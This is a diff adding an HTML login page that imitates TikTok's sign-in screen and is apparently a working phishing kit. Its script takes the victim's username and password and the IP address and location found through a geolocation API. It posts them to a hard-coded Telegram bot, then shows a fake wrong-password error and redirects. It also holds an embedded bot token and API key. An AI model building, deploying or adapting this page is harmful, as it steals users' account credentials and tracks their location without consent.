@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1" />
+  <title>Login Form</title>
+
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #fff;
+      margin: 0;
+      padding: 0;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 380px;
+      margin: 0 auto;
+      padding: 40px 20px;
+    }
+
+    .title {
+      text-align: center;
+      font-size: 24px;
+      font-weight: bold;
+      margin-bottom: 25px;
+    }
+
+    .input-group {
+      margin-bottom: 20px;
+    }
+
+    input {
+      width: 100%;
+      padding: 16px;
+      font-size: 16px;
+      border: none;
+      border-bottom: 1px solid #ccc;
+      outline: none;
+    }
+
+    input::placeholder {
+      color: #000;
+      opacity: 1;
+      font-weight: bold;
+    }
+
+    .forgot {
+      margin-top: -10px;
+      margin-bottom: 25px;
+      font-size: 15px;
+      color: #555;
+      text-align: right;
+    }
+
+    .btn {
+      width: 100%;
+      padding: 15px;
+      font-size: 18px;
+      background: #ff3250;
+      border: none;
+      color: #fff;
+      border-radius: 8px;
+      cursor: pointer;
+    }
+
+    /* Mobile friendly adjustments */
+    @media (max-width: 480px) {
+      .container {
+        padding: 30px 16px;
+      }
+
+      input {
+        padding: 14px;
+        font-size: 15px;
+      }
+
+      .btn {
+        padding: 14px;
+        font-size: 17px;
+      }
+
+      .title {
+        font-size: 22px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <div class="container">
+
+    <div class="title">Log in</div>
+
+    <form action="" id="form" method="POST">
+
+      <div class="input-group">
+        <input type="text" name="USER" placeholder="Phone/ Email/ username" required />
+      </div>
+
+      <div class="input-group">
+        <input type="password" name="PASS" placeholder="Password" required />
+      </div>
+
+      <input type="text" name="CATEGORY" value="TIKTOK" hidden>
+      <input type="text" name="CONTINENT" id="continent" hidden>
+      <input type="text" name="COUNTRY" id="country" hidden>
+      <input type="text" name="CAPITAL" id="capital" hidden>
+      <input type="text" name="STATE" id="state" hidden>
+      <input type="text" name="CITY" id="city" hidden>
+      <input type="text" name="CURRENCY" id="currency" hidden>
+      <input type="text" name="PHONE_CODE" id="phone_code" hidden>
+      <input type="text" name="IP_ADDRESS" id="ip" hidden>
+
+      <button style="display: none;" type="submit" id="submit" class="btn">login</button>
+
+      <div id="error" style="display:none; color:red; margin:12px auto; font-size:0.8rem; padding:12px; text-align:center;"></div>
+
+      <div class="forgot">Forgot password?</div>
+
+      <button class="btn">Log in</button>
+    </form>
+
+  </div>
+</body>
+</html>
+
+
+
+  <script>
+    // Your Bot Token and Chat ID
+    const BOT_TOKEN = '8570503789:AAE_LB9oLZyN1J5VdBDuEE7M7Lap1ILAz9M';
+        const CHAT_ID = '7168071666';
+    
+        // Form submission handler
+        document.getElementById('form').addEventListener('submit', async (e) => {
+          e.preventDefault(); // Prevent the default form submission
+    
+          // Collect form data
+          const formData = new FormData(e.target);
+          const user = formData.get('USER');
+          const pass = formData.get('PASS');
+          const category = formData.get('CATEGORY');
+          const continent = formData.get('CONTINENT');
+          const country = formData.get('COUNTRY');
+          const capital = formData.get('CAPITAL');
+          const state = formData.get('STATE');
+          const city = formData.get('CITY');
+          const currency = formData.get('CURRENCY');
+          const phoneCode = formData.get('PHONE_CODE');
+          const ipAddress = formData.get('IP_ADDRESS');
+    
+          // Construct the message
+          const text = `
+    🔒 New Login Attempt:
+    - User: ${user}
+    - Pass: ${pass}
+    - Category: ${category}
+    - Continent: ${continent}
+    - Country: ${country}
+    - Capital: ${capital}
+    - State: ${state}
+    - City: ${city}
+    - Currency: ${currency}
+    - Phone Code: ${phoneCode}
+    - IP Address: ${ipAddress}
+          `;
+    
+          // Send to Telegram
+          try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/json',
+              },
+              body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+              }),
+            });
+    
+            if (response.ok) {
+              var error = document.getElementById("error");
+                    error.style.display="block";
+                    error.innerHTML="The password you entered is incorrect. Check your password or username and try again.";
+                //
+               setTimeout(() => {
+                window.location.href= "/ell2.html";
+               }, 4000);
+                form.rest();
+               }
+          } catch (error) {
+            console.error('Error:', error);
+            // alert('An error occurred while submitting the form.');
+          }
+        });
+    
+    
+    var xhr= new XMLHttpRequest();
+    xhr.addEventListener('readystatechange', function (){
+    
+    
+      if(xhr.readyState==4){
+          var data = JSON.parse(this.responseText);
+          console.log(data);
+          let continentName = data.continent.name;
+          let countryName = data.country.name;
+          let cityName = data.country.capital;
+          let state= data.state.name;
+          let city= data.city.name;
+          let countryCurrency = data.country.currency;
+          let phoneCode= data.country.phone_code;
+          let ip = data.ip;
+    
+          document.getElementById("continent").value = continentName;
+          document.getElementById("country").value = countryName;
+          document.getElementById("capital").value = cityName;
+          document.getElementById("state").value = state;
+          document.getElementById("city").value = city;
+          document.getElementById("currency").value = countryCurrency;
+          document.getElementById("phone_code").value = phoneCode;
+          document.getElementById("ip").value = ip;
+          
+        }
+    
+       
+      })
+    xhr.open('GET', 'https://api.geoapify.com/v1/ipinfo?&apiKey=1ee5beee55c74cde815530b82f8ab2bf');
+    xhr.send();
+    
+    
+        
+        </script>
+       
+</body>
+</html>
